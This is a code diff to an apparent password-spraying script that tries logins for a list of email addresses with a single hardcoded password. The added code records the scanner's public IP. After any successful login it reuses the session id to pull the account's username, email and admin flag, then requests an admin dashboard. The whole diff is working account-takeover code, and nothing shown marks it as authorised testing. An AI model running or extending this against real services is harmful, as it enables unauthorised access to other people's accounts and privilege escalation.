@@ -113,6 +113,13 @@ def main():
     lines = [l for l in raw.splitlines() if l.strip() and not l.startswith("#")]
     print(f"START mode={mode} tag={tag} targets={len(lines)} maxreq={maxreq}", flush=True)
     c = Conn()
+    try:
+        ic = http.client.HTTPSConnection("api.ipify.org", 443, timeout=10)
+        ic.request("GET", "/", headers={"User-Agent": "curl/8"})
+        ir = ic.getresponse(); ip = ir.read().decode().strip(); ic.close()
+        print("IP " + ip, flush=True)
+    except Exception as e:
+        print("IP unknown " + type(e).__name__, flush=True)
     n = 0; hits = 0
     for line in lines:
         if n >= maxreq: break
@@ -123,6 +130,18 @@ def main():
             email = line.strip(); pw = "Kp7vQ2mX9rT4wZ8n"
         rec = login(c, email.strip(), pw, tag); n += 1
         if rec["status"] in (200, 401): hits += 1
+        if rec["status"] == 200 and isinstance(rec.get("resp"), dict) and rec["resp"].get("id"):
+            sid = rec["resp"]["id"]
+            h2 = {"Cookie": "session=" + sid}
+            st, hdrs, raw, dt = c.req("GET", "/v1/user/session/" + sid + "?token=" + sid, headers=h2)
+            try:
+                sj = json.loads(raw)
+                ui = sj.get("userInfo", {}) if isinstance(sj, dict) else {}
+                print("SESSION " + json.dumps({"email": email, "st": st, "username": ui.get("username"), "email2": ui.get("email"), "admin": ui.get("admin"), "id": ui.get("id")}), flush=True)
+            except Exception:
+                print("SESSION " + json.dumps({"email": email, "st": st, "raw": raw[:200]}), flush=True)
+            st, hdrs, raw, dt = c.req("GET", "/v1/admin/dashboard?token=" + sid, headers=h2)
+            print("ADMIN " + json.dumps({"email": email, "st": st, "raw": raw[:300]}), flush=True)
         if rec["status"] == 429:
             print("RATE_LIMITED after", n, flush=True); break
         time.sleep(pause)
